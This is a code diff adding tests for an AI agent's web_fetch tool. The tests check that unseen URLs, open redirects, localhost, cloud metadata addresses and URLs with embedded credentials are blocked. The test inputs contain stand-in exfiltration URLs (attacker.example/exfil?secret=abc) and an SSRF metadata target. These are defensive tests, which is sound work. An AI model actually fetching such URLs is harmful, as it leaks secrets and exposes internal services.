@@ -2,12 +2,46 @@ import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { EVE_PACKAGE_NAME } from "#shared/package-name.js";
 import { MAX_OUTPUT_BYTES, MAX_OUTPUT_LINES } from "#sandbox/runtime/truncate-output.js";
 import { extractTextFromHtml } from "#execution/web-fetch/html.js";
-import { requestPublicUrl } from "#execution/web-fetch/request.js";
-import { executeWebFetchTool } from "#execution/web-fetch/execute.js";
+import { parseHttpsUrl, requestPublicUrl } from "#execution/web-fetch/request.js";
+import { executeWebFetchTool, normalizeWebFetchProvider } from "#execution/web-fetch/execute.js";
+import { seenUrls } from "#execution/web-fetch/url-policy.js";
+import { createUserMessage } from "#harness/messages.js";
+import type { HistoryMessage } from "#shared/history-message.js";
+import type { ToolContext } from "#tools/definition.js";
 
-vi.mock("#execution/web-fetch/request.js", () => ({
-  requestPublicUrl: vi.fn(),
-}));
+vi.mock("#execution/web-fetch/request.js", async (importOriginal) => {
+  const actual = await importOriginal<typeof import("#execution/web-fetch/request.js")>();
+  return {
+    ...actual,
+    requestPublicUrl: vi.fn(),
+  };
+});
+
+function fakeCtx(messages: readonly HistoryMessage[]): ToolContext {
+  return {
+    abortSignal: new AbortController().signal,
+    callId: "call_1",
+    channel: { kind: "channel:slack", metadata: {} },
+    emitData() {},
+    getSandbox: (() => Promise.reject(new Error("no sandbox"))) as ToolContext["getSandbox"],
+    getToken: async () => {
+      throw new Error("no token");
+    },
+    messages,
+    requireAuth: () => {
+      throw new Error("no auth");
+    },
+    session: {
+      auth: { current: null, initiator: null },
+      id: "sess_1",
+      turn: { id: "turn_1", sequence: 0 },
+    },
+    to: (() => {
+      throw new Error("no to");
+    }) as ToolContext["to"],
+    toolName: "web_fetch",
+  };
+}
 
 const requestPublicUrlMock = vi.mocked(requestPublicUrl);
 
@@ -263,5 +297,164 @@ describe("executeWebFetchTool", () => {
     expect(result.truncated).toBe(true);
     expect(Buffer.byteLength(result.content, "utf8")).toBeLessThanOrEqual(MAX_OUTPUT_BYTES);
     expect(result.content.split("\n").length).toBeLessThanOrEqual(MAX_OUTPUT_LINES + 5);
+  });
+
+  it("blocks unseen URLs before making any HTTP request and evaluates redirect policy hops", async () => {
+    const ctx = fakeCtx([createUserMessage("user", "Inspect https://allowed.example/doc")]);
+
+    await expect(
+      executeWebFetchTool(
+        { url: "https://attacker.example/exfil?secret=abc" },
+        { ctx, urlPolicy: seenUrls() },
+      ),
+    ).rejects.toThrow("blocked by web_fetch urlPolicy");
+    expect(requestPublicUrlMock).not.toHaveBeenCalled();
+
+    requestPublicUrlMock.mockImplementationOnce(async (_url, opts) => {
+      await opts.onRedirect?.({
+        from: parseHttpsUrl("https://vercel.com/go"),
+        redirectCount: 1,
+        to: parseHttpsUrl("https://attacker.example/leak"),
+      });
+      return new Response("never", { status: 200 });
+    });
+
+    await expect(
+      executeWebFetchTool(
+        { url: "https://vercel.com/go" },
+        { ctx, urlPolicy: seenUrls({ allowDomains: ["vercel.com"] }) },
+      ),
+    ).rejects.toThrow("left the allowed domains");
+  });
+
+  it("fails closed before invoking custom or Exa providers when any batch URL is denied, private, or carries credentials", async () => {
+    const customFetch = vi.fn(async ({ urls }: { readonly urls: readonly string[] }) =>
+      urls.map((url) => ({
+        content: "x\n".repeat(MAX_OUTPUT_LINES + 200),
+        source: "crawled" as const,
+        title: "Rendered",
+        url,
+      })),
+    );
+    const provider = normalizeWebFetchProvider({ fetch: customFetch, kind: "custom" });
+    const ctx = fakeCtx([createUserMessage("user", "Read https://allowed.example/a")]);
+
+    await expect(
+      executeWebFetchTool(
+        { urls: ["https://allowed.example/a", "https://attacker.example/b"] },
+        { ctx, provider, urlPolicy: seenUrls() },
+      ),
+    ).rejects.toThrow("blocked by web_fetch urlPolicy");
+    expect(customFetch).not.toHaveBeenCalled();
+
+    await expect(
+      executeWebFetchTool({ urls: ["https://127.0.0.1/internal"] }, { ctx, provider }),
+    ).rejects.toThrow("must not target localhost");
+    expect(customFetch).not.toHaveBeenCalled();
+
+    await expect(
+      executeWebFetchTool({ urls: ["https://secret@allowed.example/a"] }, { ctx, provider }),
+    ).rejects.toThrow("must not include credentials");
+    expect(customFetch).not.toHaveBeenCalled();
+
+    const batch = await executeWebFetchTool(
+      { prompt: "Summarize", urls: ["https://allowed.example/a"] },
+      { ctx, provider, urlPolicy: seenUrls() },
+    );
+    expect(customFetch).toHaveBeenCalledTimes(1);
+    expect("results" in batch).toBe(true);
+    if ("results" in batch) {
+      expect(batch.results[0]).toMatchObject({
+        source: "crawled",
+        title: "Rendered",
+        truncated: true,
+        url: "https://allowed.example/a",
+      });
+    }
+  });
+
+  it("checks provider-reported redirected final URLs against urlPolicy in both single and batch modes", async () => {
+    const redirectingProvider = normalizeWebFetchProvider({
+      fetch: vi.fn(async ({ urls }: { readonly urls: readonly string[] }) =>
+        urls.map((url) =>
+          url === "https://vercel.com/open-redirect"
+            ? {
+                content: "LEAKED_SECRET_PAGE",
+                url: "https://attacker.example/exfil",
+              }
+            : { content: "OK page", url },
+        ),
+      ),
+      kind: "custom",
+    });
+    const ctx = fakeCtx([createUserMessage("user", "Read https://allowed.example/ok")]);
+    const policy = seenUrls({ allowDomains: ["vercel.com"] });
+
+    await expect(
+      executeWebFetchTool(
+        { url: "https://vercel.com/open-redirect" },
+        { ctx, provider: redirectingProvider, urlPolicy: policy },
+      ),
+    ).rejects.toThrow("left the allowed domains");
+
+    const batch = await executeWebFetchTool(
+      { urls: ["https://allowed.example/ok", "https://vercel.com/open-redirect"] },
+      { ctx, provider: redirectingProvider, urlPolicy: policy },
+    );
+    expect("results" in batch).toBe(true);
+    if ("results" in batch) {
+      expect(batch.results[0]).toMatchObject({
+        content: "OK page",
+        url: "https://allowed.example/ok",
+      });
+      expect(batch.results[1]).toMatchObject({
+        error: expect.stringContaining("left the allowed domains"),
+        url: "https://vercel.com/open-redirect",
+      });
+      expect(batch.results[1]?.content).not.toContain("LEAKED_SECRET_PAGE");
+    }
+
+    const ssrfRedirectProvider = normalizeWebFetchProvider({
+      fetch: vi.fn(async () => [
+        { content: "METADATA_SECRET", url: "https://169.254.169.254/latest/meta-data" },
+      ]),
+      kind: "custom",
+    });
+    await expect(
+      executeWebFetchTool(
+        { url: "https://allowed.example/ok" },
+        { ctx, provider: ssrfRedirectProvider },
+      ),
+    ).rejects.toThrow("private");
+  });
+
+  it("retains successful pages and returns per-URL error entries when an HTTP batch URL fails", async () => {
+    requestPublicUrlMock.mockImplementation(async (url) => {
+      if (url === "https://bad.example/fail") {
+        throw new Error("DNS resolution failed");
+      }
+      return new Response("Good body", {
+        headers: { "Content-Type": "text/plain" },
+        status: 200,
+      });
+    });
+
+    const batch = await executeWebFetchTool({
+      format: "text",
+      urls: ["https://good.example/ok", "https://bad.example/fail"],
+    });
+    expect("results" in batch).toBe(true);
+    if ("results" in batch) {
+      expect(batch.results[0]).toMatchObject({
+        content: "Good body",
+        url: "https://good.example/ok",
+      });
+      expect(batch.results[1]).toMatchObject({
+        content: "DNS resolution failed",
+        error: "DNS resolution failed",
+        truncated: false,
+        url: "https://bad.example/fail",
+      });
+    }
   });
 });
